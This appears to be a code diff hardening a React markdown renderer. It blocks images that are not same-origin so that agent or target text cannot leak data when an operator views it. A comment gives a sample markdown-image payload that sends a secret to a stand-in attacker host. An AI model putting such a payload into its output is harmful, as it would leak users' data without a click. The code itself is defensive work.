@@ -1,7 +1,41 @@
 "use client";
 
+import { ImageOff } from "lucide-react";
 import ReactMarkdown, { type Components } from "react-markdown";
 import remarkGfm from "remark-gfm";
+
+import { httpHref } from "@/lib/http-href";
+
+// Images in agent and target text are fetched by the operator's browser as soon as
+// they render, so ![x](https://attacker.example/?d=secret) would leak data without
+// a click. Only same-origin images under /api/ and /uploads/ load.
+const IMAGE_PATH = /^\/(?:api|uploads)\//;
+
+// sameOriginImageSrc returns the same-origin path to load for an image source, or
+// undefined when the image must not load. The returned value is the normalized path
+// (dot segments resolved), so what is checked is what the browser fetches.
+export function sameOriginImageSrc(src: string | undefined, origin: string | undefined): string | undefined {
+  if (!src || src.includes("\\")) {
+    return undefined;
+  }
+  const base = origin ?? "http://origin.invalid";
+  let url: URL;
+  try {
+    url = new URL(src, base);
+  } catch {
+    return undefined;
+  }
+  if (
+    url.origin !== new URL(base).origin ||
+    url.username !== "" ||
+    url.password !== "" ||
+    !IMAGE_PATH.test(url.pathname) ||
+    /%(?:2f|5c)/i.test(url.pathname)
+  ) {
+    return undefined;
+  }
+  return url.pathname + url.search + url.hash;
+}
 
 // Tailwind-styled element overrides (no typography plugin in this project, so we
 // style each element). `node` is stripped — it's not a valid DOM attribute.
@@ -17,6 +51,31 @@ const components: Components = {
   a: ({ node, ...p }) => (
     <a className="text-primary underline underline-offset-2" target="_blank" rel="noreferrer" {...p} />
   ),
+  img: ({ node, src, alt, ...p }) => {
+    const raw = typeof src === "string" ? src : undefined;
+    const safe = sameOriginImageSrc(raw, typeof window === "undefined" ? undefined : window.location.origin);
+    if (safe) {
+      // biome-ignore lint/performance/noImgElement: same-origin API content, not a static asset next/image could optimize.
+      return <img {...p} src={safe} alt={alt} className="my-1 max-w-full" />;
+    }
+    // Not loaded: show the alt text and the URL so the operator can choose to open it.
+    const href = httpHref(raw);
+    const label = (
+      <>
+        <ImageOff className="mr-1 inline size-3.5 align-text-bottom" aria-hidden="true" />
+        {alt}
+        {alt && raw ? " " : null}
+        {raw ? <span className="break-all font-mono text-xs">{raw}</span> : null}
+      </>
+    );
+    return href ? (
+      <a className="text-primary underline underline-offset-2" href={href} target="_blank" rel="noreferrer">
+        {label}
+      </a>
+    ) : (
+      <span className="text-muted-foreground">{label}</span>
+    );
+  },
   hr: () => <hr className="my-2 border-border" />,
   blockquote: ({ node, ...p }) => (
     <blockquote className="my-1 border-l-2 border-border pl-2.5 text-muted-foreground" {...p} />
